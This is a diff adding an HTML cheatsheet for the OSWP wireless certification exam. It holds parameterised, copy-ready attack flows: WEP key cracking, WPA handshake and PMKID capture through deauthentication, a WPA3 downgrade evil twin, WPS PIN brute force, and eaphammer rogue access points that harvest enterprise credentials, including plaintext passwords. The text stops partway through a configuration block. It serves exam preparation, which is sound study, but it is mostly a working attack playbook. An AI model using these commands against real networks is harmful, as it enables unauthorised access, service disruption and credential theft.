@@ -1,0 +1,1423 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>OSWP Exam Cheatsheet</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+:root{--bg:#0d1117;--card:#161b22;--border:#30363d;--text:#c9d1d9;--dim:#8b949e;--accent:#58a6ff;--green:#3fb950;--red:#f85149;--orange:#d29922;--purple:#bc8cff;--code-bg:#0d1117;--highlight:#1f6feb22}
+body{background:var(--bg);color:var(--text);font-family:'Segoe UI',system-ui,-apple-system,sans-serif;line-height:1.6;padding:0}
+h1{text-align:center;padding:24px 16px 8px;font-size:1.6rem;color:#fff}
+h1 small{display:block;font-size:.75rem;color:var(--dim);font-weight:400;margin-top:4px}
+
+/* Global Params */
+#params{background:var(--card);border-bottom:1px solid var(--border);padding:16px;position:sticky;top:0;z-index:100}
+#params .grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(200px,1fr));gap:8px;max-width:1200px;margin:0 auto}
+#params label{display:flex;flex-direction:column;font-size:.7rem;color:var(--dim);text-transform:uppercase;letter-spacing:.5px}
+#params input{margin-top:2px;background:var(--bg);border:1px solid var(--border);color:#fff;padding:6px 8px;border-radius:4px;font-family:'Cascadia Code','Fira Code',monospace;font-size:.85rem}
+#params input:focus{outline:none;border-color:var(--accent)}
+#params input::placeholder{color:#484f58}
+
+/* Scenario nav */
+#nav{max-width:1200px;margin:16px auto;padding:0 16px;display:flex;flex-wrap:wrap;gap:6px}
+.nav-btn{background:var(--card);border:1px solid var(--border);color:var(--text);padding:6px 12px;border-radius:6px;cursor:pointer;font-size:.8rem;transition:.15s}
+.nav-btn:hover,.nav-btn.active{background:var(--accent);color:#fff;border-color:var(--accent)}
+.nav-btn.wep{border-left:3px solid var(--orange)}
+.nav-btn.wpa{border-left:3px solid var(--green)}
+.nav-btn.wpa3{border-left:3px solid var(--purple)}
+.nav-btn.ent{border-left:3px solid var(--red)}
+.nav-btn.wps{border-left:3px solid var(--accent)}
+.nav-btn.open{border-left:3px solid var(--dim)}
+.nav-btn.recon{border-left:3px solid #79c0ff}
+.nav-btn.ref{border-left:3px solid var(--text)}
+
+/* Scenarios */
+#scenarios{max-width:1200px;margin:0 auto;padding:0 16px 60px}
+.scenario{display:none;margin-top:16px}
+.scenario.active{display:block}
+.scenario-title{font-size:1.2rem;color:#fff;margin-bottom:4px}
+.scenario-desc{color:var(--dim);font-size:.85rem;margin-bottom:16px}
+
+/* Steps */
+.step{background:var(--card);border:1px solid var(--border);border-radius:8px;margin-bottom:12px;overflow:hidden}
+.step-header{display:flex;align-items:center;gap:8px;padding:10px 14px;border-bottom:1px solid var(--border);cursor:default}
+.step-num{background:var(--accent);color:#fff;width:24px;height:24px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:.75rem;font-weight:700;flex-shrink:0}
+.step-title{font-size:.9rem;font-weight:600}
+.step-note{color:var(--dim);font-size:.75rem;margin-left:auto}
+
+.step-body{padding:12px 14px}
+.cmd-block{position:relative;margin-bottom:8px}
+.cmd-block .label{font-size:.7rem;color:var(--dim);margin-bottom:2px;text-transform:uppercase;letter-spacing:.3px}
+.cmd{background:var(--code-bg);border:1px solid var(--border);border-radius:4px;padding:8px 40px 8px 10px;font-family:'Cascadia Code','Fira Code',monospace;font-size:.82rem;color:var(--green);white-space:pre-wrap;word-break:break-all;line-height:1.5}
+.cmd .param{color:var(--accent);font-weight:700}
+.copy-btn{position:absolute;top:6px;right:6px;background:var(--border);border:none;color:var(--text);padding:3px 8px;border-radius:3px;cursor:pointer;font-size:.7rem;opacity:.6;transition:.15s}
+.copy-btn:hover{opacity:1;background:var(--accent);color:#fff}
+
+.conf-block{background:var(--code-bg);border:1px solid var(--border);border-radius:4px;padding:10px;font-family:'Cascadia Code','Fira Code',monospace;font-size:.8rem;color:var(--orange);white-space:pre-wrap;line-height:1.5;position:relative;margin-bottom:8px}
+.conf-block .param{color:var(--accent);font-weight:700}
+
+.note{background:#1c2128;border-left:3px solid var(--orange);padding:8px 12px;font-size:.8rem;color:var(--dim);margin-bottom:8px;border-radius:0 4px 4px 0}
+.note.tip{border-left-color:var(--green)}
+.note.warn{border-left-color:var(--red)}
+
+.terminal-label{font-size:.7rem;color:var(--red);font-weight:700;margin-bottom:4px;text-transform:uppercase;letter-spacing:.5px}
+
+footer{text-align:center;padding:20px;color:var(--dim);font-size:.75rem;border-top:1px solid var(--border)}
+</style>
+</head>
+<body>
+
+<h1>OSWP Exam Cheatsheet<small>Full attack flows with global parameters - Reset to IP</small></h1>
+
+<div id="params">
+<div class="grid">
+<label>Interface (managed)<input id="p_iface" placeholder="wlan0" value="wlan0"></label>
+<label>Monitor Interface<input id="p_mon" placeholder="wlan0mon" value="wlan0mon"></label>
+<label>2nd Interface<input id="p_iface2" placeholder="wlan1" value="wlan1"></label>
+<label>ESSID<input id="p_essid" placeholder="TargetNetwork"></label>
+<label>BSSID<input id="p_bssid" placeholder="AA:BB:CC:DD:EE:FF"></label>
+<label>Channel<input id="p_channel" placeholder="6"></label>
+<label>Your MAC<input id="p_mac" placeholder="00:11:22:33:44:55"></label>
+<label>Client MAC<input id="p_client" placeholder="FF:EE:DD:CC:BB:AA"></label>
+<label>Cracked Password<input id="p_pass" placeholder="password123"></label>
+<label>Wordlist<input id="p_wordlist" placeholder="/usr/share/wordlists/rockyou.txt" value="/usr/share/wordlists/rockyou.txt"></label>
+<label>Capture File<input id="p_cap" placeholder="capture" value="capture"></label>
+<label>Enterprise Identity<input id="p_identity" placeholder="DOMAIN\\user"></label>
+</div>
+</div>
+
+<div id="nav"></div>
+<div id="scenarios"></div>
+
+<footer>OSWP Exam Quick Reference - All flows: Kill &rarr; Monitor &rarr; Attack &rarr; Crack &rarr; .conf &rarr; Connect &rarr; IP &nbsp;|&nbsp; Includes: WEP (ARP/Frag/Chop/SKA/Caffe Latte/Hirte) &bull; WPA/WPA2 (Handshake/PMKID) &bull; WPA3 &bull; WPS &bull; Enterprise &bull; Recon</footer>
+
+<script>
+// ---- DATA ----
+const scenarios = [
+
+// ===================== TOOL INSTALLATION =====================
+{
+id:"install-tools", cat:"ref", title:"Install Required Tools", desc:"All tool/package installation commands needed for OSWP attacks.",
+steps:[
+{title:"Core Tools (apt)",cmds:[
+{c:"sudo apt update"},
+{c:"sudo apt install -y aircrack-ng"},
+{c:"sudo apt install -y hashcat"},
+{c:"sudo apt install -y asleap"},
+{c:"sudo apt install -y john"},
+{c:"sudo apt install -y macchanger"},
+{c:"sudo apt install -y bettercap"},
+{c:"sudo apt install -y mdk4"},
+{c:"sudo apt install -y hcxdumptool hcxtools",note:"for PMKID / hcxpcapngtool"},
+{c:"sudo apt install -y bully",note:"WPS alternative to reaver"},
+{c:"sudo apt install -y reaver"},
+{c:"sudo apt install -y freeradius freeradius-utils",note:"for enterprise cert generation"},
+{c:"sudo apt install -y nmap wireshark tshark"},
+]},
+{title:"hostapd-mana (compile from source)",cmds:[
+{c:"sudo apt install -y libssl-dev libnl-3-dev libnl-genl-3-dev"},
+{c:"git clone https://github.com/sensepost/hostapd-mana.git"},
+{c:"cd hostapd-mana/hostapd"},
+{c:"make -j4"},
+{c:"sudo make install"},
+]},
+{title:"eaphammer",cmds:[
+{c:"git clone https://github.com/s0lst1c3/eaphammer.git"},
+{c:"cd eaphammer"},
+{c:"sudo ./kali-setup",note:"installs dependencies on Kali"},
+]},
+{title:"berate_ap + wpa_sycophant (relay)",cmds:[
+{c:"git clone https://github.com/sensepost/berate_ap.git ~/tools/berate_ap"},
+{c:"git clone https://github.com/sensepost/wpa_sycophant.git ~/tools/wpa_sycophant"},
+]},
+]},
+
+// ===================== OPEN =====================
+{
+id:"open", cat:"open", title:"Open Network", desc:"No encryption. Connect directly.",
+steps:[
+{title:"Kill & Reset",cmds:[
+{c:"sudo airmon-ng check kill"},
+{c:"sudo airmon-ng stop {mon}",note:"if already in monitor"},
+{c:"sudo service NetworkManager start",note:"if needed"},
+]},
+{title:"Scan Networks",cmds:[
+{c:"sudo airodump-ng --band abg --manufacturer {mon}"},
+]},
+{title:"Write open.conf", conf:`network={
+    ssid="{essid}"
+    scan_ssid=1
+    key_mgmt=NONE
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c open.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WEP WITH CLIENTS =====================
+{
+id:"wep-clients", cat:"wep", title:"WEP + Clients (ARP Replay)", desc:"WEP OPN with connected clients. Fake auth + ARP replay + crack.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor Mode",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Scan for Target",cmds:[
+{c:"sudo airodump-ng --band abg --manufacturer --wps {mon}"},
+]},
+{title:"Capture Packets", note:"keep running",cmds:[
+{c:"sudo airodump-ng -w {cap} --bssid {bssid} -c {channel} {mon}"},
+]},
+{title:"Fake Authentication", note:"new terminal",cmds:[
+{c:"sudo aireplay-ng -1 0 -a {bssid} -h {mac} -e \"{essid}\" {mon}"},
+]},
+{title:"ARP Replay Attack", note:"new terminal",cmds:[
+{c:"sudo aireplay-ng --arpreplay -b {bssid} -h {mac} {mon}"},
+]},
+{title:"Deauth Client (trigger ARP)", note:"new terminal, optional",cmds:[
+{c:"sudo aireplay-ng -0 5 -a {bssid} -c {client} {mon}"},
+]},
+{title:"Crack (wait for ~20k+ IVs in #Data)",cmds:[
+{c:"sudo aircrack-ng {cap}-01.cap"},
+{c:"sudo aircrack-ng -w {wordlist} {cap}-01.cap",note:"if statistical fails"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write wep.conf", note:"use hex key WITHOUT colons, lowercase", conf:`network={
+    ssid="{essid}"
+    key_mgmt=NONE
+    wep_key0={pass}
+    wep_tx_keyidx=0
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c wep.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WEP FRAGMENTATION =====================
+{
+id:"wep-frag", cat:"wep", title:"WEP No Clients (Fragmentation)", desc:"WEP OPN without clients. Fake auth + fragmentation + forge ARP + inject.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor Mode",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Get Your MAC",cmds:[
+{c:"macchanger --show {mon}"},
+]},
+{title:"Scan for Target",cmds:[
+{c:"sudo airodump-ng --band abg --manufacturer --wps {mon}"},
+]},
+{title:"Capture Packets", note:"keep running",cmds:[
+{c:"sudo airodump-ng -w {cap} --bssid {bssid} -c {channel} {mon}"},
+]},
+{title:"Fake Authentication", note:"new terminal",cmds:[
+{c:"sudo aireplay-ng -1 0 -e \"{essid}\" -a {bssid} -h {mac} {mon}"},
+]},
+{title:"Fragmentation Attack", note:"say 'y' when asked",cmds:[
+{c:"sudo aireplay-ng -5 -b {bssid} -h {mac} {mon}"},
+]},
+{title:"Forge ARP Packet", note:"use the .xor file from step 7",cmds:[
+{c:"packetforge-ng -0 -a {bssid} -h {mac} -k 255.255.255.255 -l 255.255.255.255 -y fragment.xor -w forged-arp"},
+]},
+{title:"Re-do Fake Auth (before inject)",cmds:[
+{c:"sudo aireplay-ng -1 0 -e \"{essid}\" -a {bssid} -h {mac} {mon}"},
+]},
+{title:"Inject Forged Packet", note:"say 'y' when asked",cmds:[
+{c:"sudo aireplay-ng -2 -r forged-arp {mon}"},
+]},
+{title:"Crack",cmds:[
+{c:"sudo aircrack-ng {cap}-01.cap"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write wep.conf", conf:`network={
+    ssid="{essid}"
+    key_mgmt=NONE
+    wep_key0={pass}
+    wep_tx_keyidx=0
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c wep.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WEP CHOPCHOP =====================
+{
+id:"wep-chop", cat:"wep", title:"WEP No Clients (ChopChop)", desc:"WEP OPN without clients. Fake auth + chopchop + forge ARP + inject.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor Mode",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Get Your MAC",cmds:[
+{c:"macchanger --show {mon}"},
+]},
+{title:"Scan for Target",cmds:[
+{c:"sudo airodump-ng --band abg --manufacturer --wps {mon}"},
+]},
+{title:"Capture Packets", note:"keep running",cmds:[
+{c:"sudo airodump-ng -w {cap} --bssid {bssid} -c {channel} {mon}"},
+]},
+{title:"Fake Authentication", note:"new terminal",cmds:[
+{c:"sudo aireplay-ng -1 0 -e \"{essid}\" -a {bssid} -h {mac} {mon}"},
+]},
+{title:"ChopChop Attack", note:"say 'y', let it run",cmds:[
+{c:"sudo aireplay-ng -4 -b {bssid} -h {mac} {mon}"},
+]},
+{title:"Forge ARP Packet", note:"use the .xor file from step 7",cmds:[
+{c:"packetforge-ng -0 -a {bssid} -h {mac} -k 255.255.255.255 -l 255.255.255.255 -y chopchop.xor -w forged-arp"},
+]},
+{title:"Re-do Fake Auth",cmds:[
+{c:"sudo aireplay-ng -1 0 -e \"{essid}\" -a {bssid} -h {mac} {mon}"},
+]},
+{title:"Inject Forged Packet",cmds:[
+{c:"sudo aireplay-ng -2 -r forged-arp {mon}"},
+]},
+{title:"Crack",cmds:[
+{c:"sudo aircrack-ng {cap}-01.cap"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write wep.conf", conf:`network={
+    ssid="{essid}"
+    key_mgmt=NONE
+    wep_key0={pass}
+    wep_tx_keyidx=0
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c wep.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WEP SKA =====================
+{
+id:"wep-ska", cat:"wep", title:"WEP SKA (Shared Key Auth)", desc:"WEP with SKA. Deauth client to capture SKA keystream, then ARP replay.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor Mode",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Scan & Identify SKA", note:"AUTH column shows SKA",cmds:[
+{c:"sudo airodump-ng --band abg --manufacturer --wps {mon}"},
+]},
+{title:"Capture Packets", note:"keep running",cmds:[
+{c:"sudo airodump-ng -w {cap} --bssid {bssid} -c {channel} {mon}"},
+]},
+{title:"Deauth Client to Capture SKA Keystream", note:"new terminal",cmds:[
+{c:"sudo aireplay-ng -0 5 -a {bssid} -c {client} {mon}"},
+]},
+{title:"Fake Shared Key Auth", note:"use captured .xor keystream",cmds:[
+{c:"sudo aireplay-ng -1 0 -e \"{essid}\" -a {bssid} -h {mac} -y {cap}-01-*.xor {mon}"},
+]},
+{title:"ARP Replay Attack",cmds:[
+{c:"sudo aireplay-ng --arpreplay -b {bssid} -h {mac} {mon}"},
+]},
+{title:"Deauth Again (trigger ARP)",cmds:[
+{c:"sudo aireplay-ng -0 5 -a {bssid} -c {client} {mon}"},
+]},
+{title:"Crack",cmds:[
+{c:"sudo aircrack-ng {cap}-01.cap"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write wep.conf", conf:`network={
+    ssid="{essid}"
+    key_mgmt=NONE
+    wep_key0={pass}
+    wep_tx_keyidx=0
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c wep.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WEP CAFFE LATTE / HIRTE (CLIENT-SIDE) =====================
+{
+id:"wep-client", cat:"wep", title:"WEP Client-Side (Caffe Latte / Hirte)", desc:"No AP present. Client probing for WEP network. Fake AP with airbase-ng captures & replays client ARPs to generate IVs.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor Mode",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Find Probing Clients", note:"look for WEP probe requests in bottom pane",cmds:[
+{c:"sudo airodump-ng --band abg {mon}"},
+]},
+{title:"Get Your MAC",cmds:[
+{c:"macchanger --show {mon}"},
+]},
+{title:"Start Fake AP (Caffe Latte)", note:"-L = Caffe Latte, -N = Hirte (try both)",cmds:[
+{c:"sudo airbase-ng -a {bssid} --essid \"{essid}\" -W 1 -L -c {channel} {mon}",note:"Caffe Latte (ARP bit-flip replay)"},
+{c:"sudo airbase-ng -a {bssid} --essid \"{essid}\" -W 1 -N -c {channel} {mon}",note:"Hirte (fragmentation-based, try if Caffe Latte fails)"},
+]},
+{title:"Capture IVs on at0", note:"new terminal, at0 is created by airbase-ng",cmds:[
+{c:"sudo airodump-ng -c {channel} --bssid {bssid} -w {cap} at0"},
+]},
+{title:"Crack (wait for ~20k+ IVs in #Data)",cmds:[
+{c:"sudo aircrack-ng {cap}-01.cap"},
+]},
+{title:"Stop airbase-ng & Monitor",cmds:[
+{c:"# CTRL+C the airbase-ng terminal"},
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write wep.conf", note:"use hex key WITHOUT colons, lowercase", conf:`network={
+    ssid="{essid}"
+    key_mgmt=NONE
+    wep_key0={pass}
+    wep_tx_keyidx=0
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c wep.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WPA/WPA2 PSK =====================
+{
+id:"wpa-psk", cat:"wpa", title:"WPA/WPA2 PSK (Deauth + Handshake)", desc:"Capture 4-way handshake via deauthentication, crack with aircrack-ng.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor Mode",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Scan for Target",cmds:[
+{c:"sudo airodump-ng --band abg --manufacturer --wps {mon}"},
+]},
+{title:"Capture Handshake", note:"keep running, wait for WPA handshake message",cmds:[
+{c:"sudo airodump-ng --bssid {bssid} -c {channel} -w {cap} {mon}"},
+]},
+{title:"Deauth Client", note:"new terminal",cmds:[
+{c:"sudo aireplay-ng -0 5 -a {bssid} -c {client} {mon}"},
+{c:"sudo aireplay-ng -0 5 -a {bssid} {mon}",note:"broadcast all clients"},
+]},
+{title:"Crack Handshake",cmds:[
+{c:"sudo aircrack-ng -w {wordlist} {cap}-01.cap"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write wpa.conf", note:"set proto to WPA or WPA2 as needed", conf:`network={
+    ssid="{essid}"
+    psk="{pass}"
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    proto=WPA2
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c wpa.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WPA/WPA2 PMKID (CLIENTLESS) =====================
+{
+id:"wpa-pmkid", cat:"wpa", title:"WPA/WPA2 PMKID (Clientless)", desc:"Capture PMKID from AP's first EAPOL frame. No clients needed. Works if AP includes PMKID in RSN IE.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor Mode",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Scan for Target",cmds:[
+{c:"sudo airodump-ng --band abg --manufacturer --wps {mon}"},
+]},
+{title:"Capture PMKID with hcxdumptool", note:"CTRL+C after ~60s or when FOUND PMKID appears",cmds:[
+{c:"sudo hcxdumptool -i {mon} --filterlist_ap={bssid} --filtermode=2 --enable_status=1 -o pmkid.pcapng"},
+{c:"sudo hcxdumptool -i {mon} -c {channel} --filterlist_ap={bssid} --filtermode=2 --enable_status=1 -o pmkid.pcapng",note:"pin to specific channel"},
+]},
+{title:"Convert to Hashcat Format",cmds:[
+{c:"hcxpcapngtool pmkid.pcapng -o hash.22000"},
+{c:"cat hash.22000",note:"verify output is not empty"},
+]},
+{title:"Crack with Hashcat",cmds:[
+{c:"hashcat -a 0 -m 22000 hash.22000 {wordlist} --force"},
+]},
+{title:"Alternative: Crack with aircrack-ng", note:"convert first",cmds:[
+{c:"hcxpcapngtool --hccapx=pmkid.hccapx pmkid.pcapng",note:"convert to hccapx"},
+{c:"aircrack-ng -w {wordlist} pmkid.hccapx"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write wpa.conf", note:"set proto to WPA or WPA2 as needed", conf:`network={
+    ssid="{essid}"
+    psk="{pass}"
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    proto=WPA2
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c wpa.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WPA3 DOWNGRADE =====================
+{
+id:"wpa3-down", cat:"wpa3", title:"WPA3 SAE Downgrade", desc:"Create evil twin with WPA2 only, deauth clients from real AP, capture handshake when they connect to us.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor on 1st Interface (for recon)",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Scan for Target",cmds:[
+{c:"sudo airodump-ng --band abg --manufacturer --wps {mon}"},
+]},
+{title:"Stop Monitor (need managed for hostapd)",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write rogue.conf", note:"use 2nd interface for the evil twin", conf:`interface={iface2}
+driver=nl80211
+hw_mode=g
+channel={channel}
+ssid={essid}
+mana_wpaout=hostapd.hccapx
+wpa=2
+wpa_key_mgmt=WPA-PSK
+wpa_pairwise=TKIP CCMP
+wpa_passphrase=12345678`},
+{title:"Run Evil Twin", note:"CTRL+C when you see AP-STA-POSSIBLE-PSK-MISMATCH",cmds:[
+{c:"sudo hostapd-mana rogue.conf"},
+]},
+{title:"Deauth Clients from Real AP", note:"new terminal, use monitor on 1st interface",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+{c:"sudo iwconfig {mon} channel {channel}"},
+{c:"sudo aireplay-ng -0 0 -a {bssid} -c {client} {mon}"},
+]},
+{title:"Crack with Hashcat",cmds:[
+{c:"hashcat -a 0 -m 2500 hostapd.hccapx {wordlist} --force"},
+{c:"# If 2500 fails, convert to 22000:"},
+{c:"hcxhash3cap --hccapx=hostapd.hccapx -c aux.pcap"},
+{c:"hcxpcapngtool aux.pcap -o hash.22000"},
+{c:"hashcat -a 0 -m 22000 hash.22000 {wordlist} --force"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write wpa.conf (downgraded WPA2)", conf:`network={
+    ssid="{essid}"
+    psk="{pass}"
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    proto=WPA2
+}`},
+{title:"Write sae.conf (direct WPA3-SAE)", note:"use if AP requires SAE connection", conf:`network={
+    ssid="{essid}"
+    sae_password="{pass}"
+    key_mgmt=SAE
+    ieee80211w=2
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c wpa.conf"},
+{c:"# Or for WPA3-SAE direct:"},
+{c:"sudo wpa_supplicant -i {iface} -c sae.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WPS PIXIE DUST =====================
+{
+id:"wps-pixie", cat:"wps", title:"WPS Pixie Dust (Offline)", desc:"Fast offline WPS attack. Works if AP has weak PRNG.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor Mode",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Find WPS-Enabled APs", note:"Lck must be No",cmds:[
+{c:"wash -i {mon}"},
+{c:"wash -i {mon} -5",note:"scan 5GHz too"},
+]},
+{title:"Fake Auth (keep running)", note:"new terminal",cmds:[
+{c:"sudo aireplay-ng --fakeauth 30 -a {bssid} -h {mac} {mon}"},
+]},
+{title:"Pixie Dust Attack", note:"new terminal",cmds:[
+{c:"reaver -b {bssid} -i {mon} -v -K -c {channel}"},
+{c:"# Bully alternative (if reaver fails):"},
+{c:"bully -b {bssid} -c {channel} -d {mon}",note:"-d enables Pixie Dust"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write wpa.conf", note:"reaver outputs the PSK", conf:`network={
+    ssid="{essid}"
+    psk="{pass}"
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    proto=WPA2
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c wpa.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WPS ONLINE =====================
+{
+id:"wps-online", cat:"wps", title:"WPS Online Brute Force", desc:"Online PIN brute force. Slow but reliable if WPS is not locked.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor Mode",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Find WPS-Enabled APs",cmds:[
+{c:"wash -i {mon}"},
+]},
+{title:"Check Known PINs (optional)",cmds:[
+{c:"source /usr/share/airgeddon/known_pins.db"},
+{c:"echo ${{PINDB[\"{bssid_prefix}\"]}}",note:"first 3 bytes without colons"},
+]},
+{title:"Fake Auth (keep running)", note:"new terminal",cmds:[
+{c:"sudo aireplay-ng --fakeauth 30 -a {bssid} -h {mac} {mon}"},
+]},
+{title:"Online Brute Force", note:"new terminal",cmds:[
+{c:"reaver -i {mon} -b {bssid} -SNLAsvv -d 1 -r 5:3 -c {channel}"},
+{c:"# Bully alternative (if reaver fails):"},
+{c:"bully -b {bssid} -c {channel} -e {essid} {mon}"},
+]},
+{title:"NULL PIN Attack", note:"try before brute force",cmds:[
+{c:"reaver -i {mon} -b {bssid} -p '' -vvv -c {channel}",note:"empty string PIN"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write wpa.conf", conf:`network={
+    ssid="{essid}"
+    psk="{pass}"
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    proto=WPA2
+}`},
+{title:"Connect",cmds:[
+{c:"sudo wpa_supplicant -i {iface} -c wpa.conf"},
+]},
+{title:"Get IP", note:"new terminal",cmds:[
+{c:"sudo dhclient {iface} -v"},
+]},
+]},
+
+// ===================== WPA ENTERPRISE - EAPHAMMER =====================
+{
+id:"ent-eaphammer", cat:"ent", title:"WPA Enterprise (eaphammer)", desc:"Fake AP with eaphammer to capture EAP hashes, crack, connect.",
+steps:[
+{title:"Kill Processes",cmds:[
+{c:"sudo airmon-ng check kill"},
+]},
+{title:"Start Monitor on Recon Interface",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+]},
+{title:"Scan for MGT Network", note:"AUTH column = MGT",cmds:[
+{c:"sudo airodump-ng --band abg --manufacturer --wps {mon}"},
+]},
+{title:"Capture to Extract Identity", note:"look for EAP Identity in Wireshark",cmds:[
+{c:"sudo airodump-ng {mon} -w {cap} -c {channel} --wps"},
+{c:"tshark -r {cap}-01.cap -Y '(eap && wlan.ra == {bssid}) && (eap.identity)' -T fields -e eap.identity"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Run eaphammer", note:"uses 2nd interface in managed mode",cmds:[
+{c:"cd /root/tools/eaphammer"},
+{c:"python3 ./eaphammer --cert-wizard",note:"first time only"},
+{c:"python3 ./eaphammer -i {iface2} --auth wpa-eap --essid \"{essid}\" --creds --negotiate balanced"},
+{c:"# GTC downgrade (captures plaintext password, no cracking needed):"},
+{c:"python3 ./eaphammer -i {iface2} --auth wpa-eap --essid \"{essid}\" --creds --negotiate gtc-downgrade"},
+{c:"# Weakest negotiation (tries weakest EAP methods first):"},
+{c:"python3 ./eaphammer -i {iface2} --auth wpa-eap --essid \"{essid}\" --creds --negotiate weakest"},
+]},
+{title:"Deauth Clients", note:"new terminal, use monitor on 1st interface",cmds:[
+{c:"sudo airmon-ng start {iface}"},
+{c:"sudo iwconfig {mon} channel {channel}"},
+{c:"sudo aireplay-ng -0 0 -a {bssid} -c {client} {mon}"},
+]},
+{title:"Crack Hash",cmds:[
+{c:"cat ~/eaphammer/logs/hostapd-eaphammer.log | grep hashcat | awk '{{print $3}}' > hashcat.5500"},
+{c:"hashcat -a 0 -m 5500 hashcat.5500 {wordlist} --force"},
+]},
+{title:"Stop Monitor",cmds:[
+{c:"sudo airmon-ng stop {mon}"},
+]},
+{title:"Write enterprise.conf", conf:`network={
+    ssid="{essid}"
+    scan_ssid=1
